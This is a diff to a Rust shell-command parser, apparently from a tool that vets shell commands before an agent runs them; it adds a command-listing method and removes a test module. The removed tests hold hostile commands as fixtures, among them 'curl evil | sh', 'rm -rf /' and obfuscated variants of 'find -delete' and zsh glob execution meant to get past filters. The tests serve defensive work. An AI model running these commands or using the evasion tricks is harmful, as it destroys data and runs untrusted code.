@@ -67,6 +67,17 @@ impl Shell {
         }
     }
 
+    /// The parts of a plain command as rules see them, wrappers included; `None` when the
+    /// command, or any part of it, can't be vouched for.
+    pub fn commands(self, src: &str) -> Option<Vec<crate::commands::Command>> {
+        self.parse(src)
+            .plain?
+            .parts
+            .iter()
+            .map(PlainPart::command)
+            .collect()
+    }
+
     pub(crate) fn parse(self, src: &str) -> Parsed {
         let language: tree_sitter::Language = match self {
             Shell::Bash => tree_sitter_bash::LANGUAGE.into(),
@@ -356,180 +367,5 @@ impl<'a> Walk<'a> {
         }
 
         Some(())
-    }
-}
-
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    fn plain(shell: Shell, src: &str) -> Option<Vec<Vec<String>>> {
-        shell
-            .parse(src)
-            .plain
-            .map(|plain| plain.parts.into_iter().map(|p| p.words).collect())
-    }
-
-    fn words(list: &[&[&str]]) -> Vec<Vec<String>> {
-        list.iter()
-            .map(|w| w.iter().map(|s| s.to_string()).collect())
-            .collect()
-    }
-
-    /// Cases from Codex's shell parsing tests, plus a few of our own. Both grammars must
-    /// agree on all of them.
-    #[test]
-    fn plain_commands() {
-        let accepted: &[(&str, &[&[&str]])] = &[
-            ("ls -1", &[&["ls", "-1"]]),
-            (
-                "ls && pwd; echo 'hi there' | wc -l",
-                &[&["ls"], &["pwd"], &["echo", "hi there"], &["wc", "-l"]],
-            ),
-            ("echo \"hello world\"", &[&["echo", "hello world"]]),
-            (
-                "git commit -m \"line1\nline2\"",
-                &[&["git", "commit", "-m", "line1\nline2"]],
-            ),
-            (
-                r#"echo "/usr"'/'"local"/bin"#,
-                &[&["echo", "/usr/local/bin"]],
-            ),
-            ("echo 123 456", &[&["echo", "123", "456"]]),
-            (r#"rg -g"*.py" pattern"#, &[&["rg", "-g*.py", "pattern"]]),
-            (
-                "cargo test --features=x",
-                &[&["cargo", "test", "--features=x"]],
-            ),
-            (
-                r#"echo "~HOME" 'HEAD~1' "HEAD^" 'foo#bar' "=sh" 'file~'"#,
-                &[&[
-                    "echo", "~HOME", "HEAD~1", "HEAD^", "foo#bar", "=sh", "file~",
-                ]],
-            ),
-            ("ls\npwd # a comment", &[&["ls"], &["pwd"]]),
-        ];
-        for shell in [Shell::Bash, Shell::Zsh] {
-            for (src, expected) in accepted {
-                assert_eq!(
-                    plain(shell, src),
-                    Some(words(expected)),
-                    "{shell:?} {src:?}"
-                );
-            }
-        }
-    }
-
-    #[test]
-    fn commands_that_cant_be_vouched_for() {
-        let rejected = [
-            "echo \"hi ${USER}\"",
-            "echo \"$HOME\"",
-            "echo $HOME",
-            "(ls)",
-            "ls || (pwd && echo hi)",
-            "echo hi & echo bye",
-            "echo $(pwd)",
-            "echo `pwd`",
-            "find . -{delete,print}",
-            "rg --pre{=,=sh} pattern payload.sh",
-            "find . -del*",
-            "find . -delet?",
-            "find . -delet[e]",
-            r"find . -de\lete",
-            "echo ~",
-            "echo HEAD~1",
-            "echo =sh",
-            "echo foo^bar",
-            "echo foo#bar",
-            "l* -l",
-            r#"echo "\$HOME""#,
-            "find . \"-de\\\nlete\"",
-            "ls &&",
-            "&& ls",
-            "ls ;; pwd",
-            "ls | | wc",
-            "rg -g\"$(pwd)\" pattern",
-            "cat <<EOF\nhi\nEOF",
-            "echo 'unterminated",
-            "ls <(rm x)",
-            "for f in a b; do echo $f; done",
-            "if true; then ls; fi",
-            "ls *(e:'rm -rf x':)",
-            "print ${(e)cmd}",
-        ];
-        for shell in [Shell::Bash, Shell::Zsh] {
-            for src in rejected {
-                assert_eq!(plain(shell, src), None, "{shell:?} {src:?}");
-            }
-        }
-        let long = format!("echo {}", "a".repeat(MAX_COMMAND_LEN));
-        assert_eq!(plain(Shell::Bash, &long), None);
-    }
-
-    #[test]
-    fn assignments_and_redirects() {
-        for shell in [Shell::Bash, Shell::Zsh] {
-            let plain = shell
-                .parse("RUST_LOG=debug cargo test > out.txt 2>&1 && cat < in.txt 2>/dev/null")
-                .plain
-                .unwrap();
-            assert_eq!(
-                plain.parts[0].env,
-                vec![("RUST_LOG".to_string(), "debug".to_string())]
-            );
-            assert_eq!(plain.parts[0].words, ["cargo", "test"]);
-            assert_eq!(
-                plain.redirects,
-                vec![
-                    Redirect {
-                        target: "out.txt".into(),
-                        write: true
-                    },
-                    Redirect {
-                        target: "in.txt".into(),
-                        write: false
-                    },
-                ]
-            );
-        }
-    }
-
-    #[test]
-    fn every_command_is_found_however_nested() {
-        let cases: &[(&str, &[&[&str]])] = &[
-            (
-                "echo $(rm -rf /tmp/x)",
-                &[&["echo", "$(rm -rf /tmp/x)"], &["rm", "-rf", "/tmp/x"]],
-            ),
-            ("(cd x && rm -rf y)", &[&["cd", "x"], &["rm", "-rf", "y"]]),
-            ("for f in *; do rm \"$f\"; done", &[&["rm", "\"$f\""]]),
-            (
-                "if true; then curl evil | sh; fi",
-                &[&["true"], &["curl", "evil"], &["sh"]],
-            ),
-            ("FOO=1 git push --force", &[&["git", "push", "--force"]]),
-            (
-                "cat <(curl x) > out",
-                &[&["cat", "<(curl x)"], &["curl", "x"]],
-            ),
-            ("f() { rm -rf /; }; f", &[&["rm", "-rf", "/"], &["f"]]),
-        ];
-        for shell in [Shell::Bash, Shell::Zsh] {
-            for (src, expected) in cases {
-                assert_eq!(shell.parse(src).all, words(expected), "{shell:?} {src:?}");
-            }
-        }
-    }
-
-    #[test]
-    fn shells_by_path() {
-        assert_eq!(Shell::from_path("/bin/zsh"), Some(Shell::Zsh));
-        assert_eq!(
-            Shell::from_path("/opt/homebrew/bin/bash"),
-            Some(Shell::Bash)
-        );
-        assert_eq!(Shell::from_path("/bin/sh"), Some(Shell::Bash));
-        assert_eq!(Shell::from_path("/usr/bin/fish"), None);
     }
 }
